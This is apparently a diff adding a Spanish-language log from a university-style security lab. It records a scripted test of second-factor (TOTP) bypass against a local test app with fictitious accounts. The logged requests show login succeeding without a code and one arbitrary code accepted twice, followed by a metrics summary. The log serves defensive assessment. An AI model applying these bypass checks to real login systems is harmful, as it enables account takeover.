@@ -1,0 +1,40 @@
+﻿==============================================================================
+ATA-04 - Bypass del segundo factor TOTP
+==============================================================================
+Fecha y hora local : 2026-12-10 16:05:47 -05:00
+Celula / fase      : C2 / DIAG / momento ANTES
+Herramienta        : PowerShell 5.1.26100.9818 + System.Net.Http.HttpClient (script ATA-04_bypass_totp.ps1)
+Sistema operativo  : Microsoft Windows NT 10.0.26300.0
+Objetivo           : http://127.0.0.1:3000 (laboratorio local, datos ficticios)
+git HEAD           : 39494f4d518aa8ecab7d2ccf4f72e1e655280cbc
+git describe       : v0.1-repo-9-g39494f4
+Arbol software/    : HEAD=96d5464488961cafe9673944b7dccde564e7e1cc | v0.1-repo=96d5464488961cafe9673944b7dccde564e7e1cc | identicos: si
+software/ sin cambios locales: si
+[reset] Restaurando el seed ficticio: docker exec sga_iam_app node db/reset.js
+[reset] [DB] Esquema aplicado correctamente desde db/schema.sql
+[reset] [DB] Datos ficticios cargados desde GRUPO_1_DEFINICION_SOFTWARE/datos_ficticios/seed.sql
+[reset] [DB] Entorno de laboratorio reiniciado en estado limpio.
+Healthcheck        : HTTP 200 {"estado":"ok","servicio":"sga-iam-laboratorio","version":"0.1.0","bd":"conectada"}
+------------------------------------------------------------------------------
+Cuenta: estudiante5@example.test | codigo usado en el paso 2: 123456 (arbitrario, no es un TOTP real)
+------------------------------------------------------------------------------
+Paso 1: login solo con contrasena.
+#001 16:05:51.070 atacante POST /api/auth/login -> HTTP 200 (63 ms) sin codigoTotp
+      respuesta: {"accessToken":"tok#2f7b06db0452(len=307)","refreshToken":"tok#97cc75a27840(len=223)","expiraEn":"24h","sesionesActivas":1,"usuario":{"id":11,"nombreCompleto":"Gabriel Ortiz","correo":"estudiante5@example.test","rol":"estudiante"}}
+#002 16:05:51.131 atacante GET /api/auth/perfil [Bearer tok#2f7b06db0452(len=307)] -> HTTP 200 (14 ms) uso de la sesion obtenida sin segundo factor
+      respuesta: {"usuario":{"id":11,"nombre_completo":"Gabriel Ortiz","correo":"estudiante5@example.test","rol":"estudiante","totp_habilitado":false,"creado_en":"2026-12-10T21:05:49.625Z"},"sesionesActivas":1,"jtiActual":"18462585-5aae-40d0-98e9-2ebad41c6983"}
+      totp_habilitado en el perfil: False
+------------------------------------------------------------------------------
+Paso 2: el mismo codigo se envia dos veces.
+#003 16:05:51.290 atacante POST /api/auth/login -> HTTP 200 (72 ms) codigo, 1er uso
+      respuesta: {"accessToken":"tok#41fdf92b12e7(len=307)","refreshToken":"tok#0bb8e5a4dbbf(len=223)","expiraEn":"24h","sesionesActivas":2,"usuario":{"id":11,"nombreCompleto":"Gabriel Ortiz","correo":"estudiante5@example.test","rol":"estudiante"}}
+#004 16:05:51.381 atacante POST /api/auth/login -> HTTP 200 (33 ms) mismo codigo, 2do uso
+      respuesta: {"accessToken":"tok#f70ec9405419(len=307)","refreshToken":"tok#6ecd61d82191(len=223)","expiraEn":"24h","sesionesActivas":3,"usuario":{"id":11,"nombreCompleto":"Gabriel Ortiz","correo":"estudiante5@example.test","rol":"estudiante"}}
+------------------------------------------------------------------------------
+RESUMEN DE METRICAS (ATA-04)
+  - Acceso sin codigo TOTP: si (HTTP 200) si o no
+  - Servidor responde mfa_required: no si o no
+  - Mismo codigo aceptado dos veces: si (HTTP 200 y 200) si o no
+  - Nota de interpretacion: codigo arbitrario: mide si el servidor valida el campo, no el replay de un TOTP real texto
+Fin                : 2026-12-10 16:05:51 -05:00
+==============================================================================
